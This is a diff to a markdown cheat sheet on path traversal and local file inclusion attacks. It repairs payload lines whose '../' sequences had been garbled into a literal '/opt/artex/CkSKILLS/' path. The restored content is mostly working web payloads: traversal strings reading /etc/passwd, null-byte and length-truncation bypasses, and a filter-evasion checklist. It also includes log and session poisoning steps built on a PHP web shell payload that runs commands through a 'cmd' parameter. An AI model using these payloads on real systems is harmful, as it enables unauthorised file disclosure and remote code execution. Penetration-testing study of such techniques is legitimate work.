@@ -288,8 +288,8 @@ Express URL-decodes `req.params` before `path.join`:
 
 ```text
 GET /files/..%2f..%2f..%2fetc%2fpasswd
-req.params.name = "/opt/artex/CkSKILLS/etc/passwd" (already decoded)
-path.join(__dirname, 'uploads', '/opt/artex/CkSKILLS/etc/passwd') = /etc/passwd
+req.params.name = "../../../etc/passwd" (already decoded)
+path.join(__dirname, 'uploads', '../../../etc/passwd') = /etc/passwd
 ```
 
 ### `express.static()` quirks
@@ -388,7 +388,7 @@ http://target.com/index.php?page=home
 → Opens: /var/www/html/pages/home.php
 
 Traversal attack:
-http://target.com/index.php?page=/opt/artex/CkSKILLS/../etc/passwd
+http://target.com/index.php?page=../../../../etc/passwd
 → Opens: /etc/passwd
 ```
 
@@ -399,7 +399,7 @@ The filtering strategy determines which encoding to use:
 
 ### Basic
 ```
-/opt/artex/CkSKILLS/etc/passwd
+../../../etc/passwd
 ..\..\..\windows\system32\drivers\etc\hosts  (Windows)
 ```
 
@@ -436,8 +436,8 @@ The filtering strategy determines which encoding to use:
 
 ### Null Byte Injection (legacy PHP < 5.3.4)
 ```
-/opt/artex/CkSKILLS/../etc/passwd%00.jpg   ← %00 truncates string, strips .jpg extension
-/opt/artex/CkSKILLS/../etc/passwd%00.php
+../../../../etc/passwd%00.jpg   ← %00 truncates string, strips .jpg extension
+../../../../etc/passwd%00.php
 ```
 
 ---
@@ -498,7 +498,7 @@ User-Agent: <?php system($_GET['cmd']); ?>
 ```
 **Step 2**: Include the log file via LFI:
 ```
-?page=/opt/artex/CkSKILLS/../var/log/apache2/access.log&cmd=id
+?page=../../../../var/log/apache2/access.log&cmd=id
 ```
 
 ### SSH Log Poisoning
@@ -512,7 +512,7 @@ Then include `/var/log/auth.log`.
 **Step 1**: Send PHP code in session-stored parameter (e.g., username), triggering storage in session file
 **Step 2**: Include session file:
 ```
-?page=/opt/artex/CkSKILLS/../tmp/sess_SESSIONID&cmd=id
+?page=../../../../tmp/sess_SESSIONID&cmd=id
 ```
 Find session ID from cookie `PHPSESSID`.
 
@@ -567,13 +567,13 @@ Host a `shell.txt` with `<?php system($_GET['cmd']); ?>`.
 
 PHP has a historical path length limit. Pad with `.` or `/./` to truncate appended extension:
 ```
-?page=/opt/artex/CkSKILLS/../etc/passwd/./././././././././././............ (255+ chars)
+?page=../../../../etc/passwd/./././././././././././............ (255+ chars)
 ```
 When server appends `.php`, the truncation drops it.
 
 Or null byte if PHP < 5.3.4:
 ```
-?page=/opt/artex/CkSKILLS/../etc/passwd%00
+?page=../../../../etc/passwd%00
 ```
 
 ---
@@ -599,7 +599,7 @@ When `../` is stripped or blocked:
 □ Try overlong UTF-8: ..%c0%af / ..%ef%bc%8f
 □ Try mixed: ..%2F or ..%5C (backslash on Linux)
 □ Try redundant sequences: ....// or ..././ (strip once → still ../)
-□ Try null byte: //opt/artex/CkSKILLS/etc/passwd%00
+□ Try null byte: /../../../etc/passwd%00
 □ Try absolute path: /etc/passwd (if no path prefix added)
 □ Try Windows UNC (Windows server): \\127.0.0.1\C$\Windows\win.ini
 ```
